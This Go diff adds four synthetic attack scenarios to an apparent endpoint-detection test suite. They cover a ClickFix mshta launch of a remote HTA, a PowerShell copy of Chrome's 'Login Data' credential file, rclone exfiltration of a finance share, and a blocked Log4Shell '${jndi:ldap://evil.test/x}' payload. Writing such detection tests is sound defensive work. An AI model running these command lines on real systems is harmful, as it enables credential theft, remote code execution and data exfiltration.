@@ -321,5 +321,68 @@ func scenariosTacticsPartB() []Scenario {
 					"10.10.1.25", 54300, "198.51.100.155", 443, "ESTABLISHED"),
 			},
 		},
+		{
+			ID:        "ATK-33",
+			Name:      "ClickFix / Fake CAPTCHA lanzando mshta remoto desde Explorer",
+			Tactic:    "execution",
+			Technique: "T1204.002",
+			AgentOS:   "windows",
+			Malicious: true,
+			Events: []*pb.Event{
+				makeProcEvent("atk-33", "WS-01", ts, 9601, 4100, "mshta.exe",
+					`C:\Windows\System32\mshta.exe`,
+					`mshta.exe https://verify-human.example/captcha.hta`,
+					`C:\Windows\explorer.exe`, `C:\Windows\explorer.exe`, `CORP\alice`, benignSHA256),
+			},
+		},
+		{
+			ID:        "ATK-34",
+			Name:      "Infostealer leyendo base de datos Login Data de Chrome desde PowerShell",
+			Tactic:    "credential-access",
+			Technique: "T1555.003",
+			AgentOS:   "windows",
+			Malicious: true,
+			Events: []*pb.Event{
+				makeProcEvent("atk-34", "WS-01", ts, 9602, 4100, "powershell.exe",
+					`C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`,
+					`powershell.exe -Command Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" C:\Temp\ld.db`,
+					`C:\Windows\System32\cmd.exe`, `C:\Windows\System32\cmd.exe`, `CORP\alice`, benignSHA256),
+			},
+		},
+		{
+			ID:        "ATK-35",
+			Name:      "Doble extorsion exfiltrando datos con rclone copy hacia almacenamiento remoto",
+			Tactic:    "exfiltration",
+			Technique: "T1567.002",
+			AgentOS:   "windows",
+			Malicious: true,
+			Events: []*pb.Event{
+				makeProcEvent("atk-35", "SRV-FS-01", ts, 9603, 4200, "rclone.exe",
+					`C:\Users\Public\rclone.exe`,
+					`rclone.exe copy D:\Finance remote:drop-bucket --transfers=8`,
+					`C:\Windows\System32\cmd.exe`, `C:\Windows\System32\cmd.exe`, `CORP\svc`, sampleTestSHA),
+			},
+		},
+		{
+			ID:        "ATK-36",
+			Name:      "Escudo Virtual CVE-2021-44228 Log4Shell bloquea intento de explotacion JNDI",
+			Tactic:    "initial-access",
+			Technique: "T1190",
+			AgentOS:   "linux",
+			Malicious: true,
+			Events: []*pb.Event{
+				{
+					EventId:   "atk-36",
+					HostId:    "SRV-WEB-01",
+					EventType: pb.EventType_EVENT_TYPE_HASH,
+					Timestamp: ts,
+					EventData: &pb.Event_Hash{Hash: &pb.HashEvent{
+						FilePath:    "/api/login",
+						ProcessName: `vpatch:{"rule_id":"vp-cve-2021-44228-log4shell","cve_id":"CVE-2021-44228","rule_name":"Log4Shell JNDI RCE Shield","layer":"http_waf","action_taken":"blocked","severity":"critical","client_ip":"203.0.113.99","method":"GET","path":"/api/login","pattern_id":"jndi-lookup","matched_snippet":"${jndi:ldap://evil.test/x}","timestamp":1700000000}`,
+						Timestamp:   ts,
+					}},
+				},
+			},
+		},
 	}
 }
